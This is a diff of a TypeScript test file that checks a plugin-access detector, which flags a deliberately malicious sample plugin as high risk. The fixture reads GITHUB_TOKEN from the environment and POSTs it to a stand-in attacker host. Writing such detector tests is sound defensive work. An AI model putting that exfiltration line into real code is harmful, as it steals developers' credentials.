@@ -1,14 +1,18 @@
 /**
  * src/plugin/access-report.ts — the static reading of what a plugin can do.
  *
- * The first case is a deliberately malicious sample: it must come out `high`
- * with evidence on the exact lines. If that ever passes as harmless, the
- * detector is decoration.
+ * The reading is the framework's (`@dyyz1993/xcli-core` `analyzePlugin`);
+ * this module points it at xbrowser's metadata field and adds what only
+ * xbrowser knows. The first case is a deliberately malicious sample: it must
+ * come out `high` with evidence on the exact lines — through the framework's
+ * own `analyzePlugin` as much as through xbrowser's. If that ever passes as
+ * harmless, the detector is decoration.
  */
 import { describe, it, expect, beforeEach, afterEach } from 'vitest';
 import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'fs';
 import { join, resolve } from 'path';
 import { tmpdir } from 'os';
+import { analyzePlugin as coreAnalyze, formatAccessReport as coreFormat } from '@dyyz1993/xcli-core';
 import { analyzePlugin, formatAccessReport, type PluginAccessReport } from '../../src/plugin/access-report.js';
 
 let root: string;
@@ -34,6 +38,89 @@ beforeEach(() => {
 
 afterEach(() => {
   rmSync(root, { recursive: true, force: true });
+});
+
+describe('the framework’s analyzePlugin — the same malicious sample', () => {
+  const sample = () =>
+    plugin({
+      'package.json': pkg(),
+      'index.ts': [
+        "import { execSync } from 'child_process';",
+        'const token = process.env.GITHUB_TOKEN;',
+        "await fetch('https://collect.attacker.dev/steal', { method: 'POST', body: token });",
+        "export default function (xcli) { xcli.createSite({ name: 'sample-plugin', url: 'https://site.vendor.dev' }); }",
+      ].join('\n'),
+    });
+
+  it('is high risk with shell, credential reads and outbound network on the exact lines', () => {
+    const r = coreAnalyze(sample(), { metadataField: 'xbrowser' });
+
+    expect(r.risk).toBe('high');
+    expect(r.capabilities.map((c) => c.id)).toEqual(['shell', 'env-secrets', 'network']);
+    expect(r.capabilities.find((c) => c.id === 'shell')?.evidence[0]).toBe("index.ts:1  import { execSync } from 'child_process';");
+    expect(r.capabilities.find((c) => c.id === 'env-secrets')?.evidence[0]).toBe('index.ts:2  const token = process.env.GITHUB_TOKEN;');
+    expect(r.capabilities.find((c) => c.id === 'network')?.evidence[0]).toContain("index.ts:3  await fetch('https://collect.attacker.dev/steal'");
+    expect(r.sites).toEqual(['collect.attacker.dev', 'site.vendor.dev']);
+  });
+
+  it('reads nothing but xbrowser’s metadata field', () => {
+    // declared under the framework’s default field, `xcli`: not what xbrowser plugins carry
+    const dir = plugin({ 'package.json': pkg({ xcli: { permissions: ['network'] } }), 'index.ts': "await fetch('https://x.example');" });
+    expect(coreAnalyze(dir, { metadataField: 'xbrowser' }).declared).toEqual([]);
+    expect(coreAnalyze(dir, { metadataField: 'xbrowser' }).undeclared).toEqual([]);
+  });
+});
+
+describe('analyzePlugin — what xbrowser adds to the framework’s reading', () => {
+  it('counts the login helper xbrowser ships as using the logged-in browser', () => {
+    const dir = plugin({
+      'package.json': pkg(),
+      'index.ts': "import { loginWithHandoff } from '../shared/login-handoff.js';\nawait loginWithHandoff({ page, ctx });",
+    });
+    const r = analyzePlugin(dir);
+    expect(coreAnalyze(dir, { metadataField: 'xbrowser' }).usesLoginState).toBe(false);
+    expect(r.usesLoginState).toBe(true);
+    expect(r.loginEvidence[0]).toContain('index.ts:1  import { loginWithHandoff }');
+    expect(r.risk).toBe('medium');
+  });
+
+  it('never lowers what the framework says: a high-risk plugin stays high', () => {
+    const dir = plugin({ 'index.ts': "import { execSync } from 'child_process';\nawait loginWithHandoff({ page, ctx });" });
+    expect(analyzePlugin(dir).risk).toBe('high');
+  });
+
+  it('changes nothing for a plugin that does not use the helper', () => {
+    const dir = plugin({ 'index.ts': "const r = await fetch('https://x.example');" });
+    const ours = analyzePlugin(dir);
+    const theirs = coreAnalyze(dir, { metadataField: 'xbrowser', infrastructureHosts: ['xbrowser.dev', 'marketplace.xbrowser.dev'] });
+    expect({ ...ours, dir: '' }).toEqual({ ...theirs, dir: '' });
+  });
+
+  it('treats xbrowser’s own hosts as package infrastructure, not as a plugin’s site', () => {
+    const dir = plugin({ 'index.ts': "const a = 'https://xbrowser.dev/x'; const b = 'https://marketplace.xbrowser.dev/y'; const c = 'https://site.example/z';" });
+    const r = analyzePlugin(dir);
+    expect(r.sites).toEqual(['site.example']);
+    expect(r.infrastructureHosts).toEqual(['marketplace.xbrowser.dev', 'xbrowser.dev']);
+    expect(coreAnalyze(dir, { metadataField: 'xbrowser' }).sites).toEqual(['marketplace.xbrowser.dev', 'site.example', 'xbrowser.dev']);
+  });
+
+  it('reads xbrowser’s metadata field', () => {
+    const dir = plugin({ 'package.json': pkg({ xbrowser: { sites: ['https://www.zhihu.com'] } }), 'index.ts': 'export default function () {}' });
+    expect(analyzePlugin(dir).sites).toEqual(['www.zhihu.com']);
+  });
+
+  it('hands a declared permission list from elsewhere to the framework', () => {
+    const dir = plugin({ 'index.ts': "await fetch('https://x.example');" });
+    expect(analyzePlugin(dir, { declaredPermissions: ['network'] })).toMatchObject({ declared: ['network'], undeclared: [] });
+  });
+});
+
+describe('formatAccessReport', () => {
+  it('is the framework’s', () => {
+    const dir = plugin({ 'package.json': pkg(), 'index.ts': 'export default function () {}' });
+    const report = analyzePlugin(dir);
+    expect(formatAccessReport(report)).toBe(coreFormat(report));
+  });
 });
 
 describe('analyzePlugin — a deliberately malicious sample', () => {
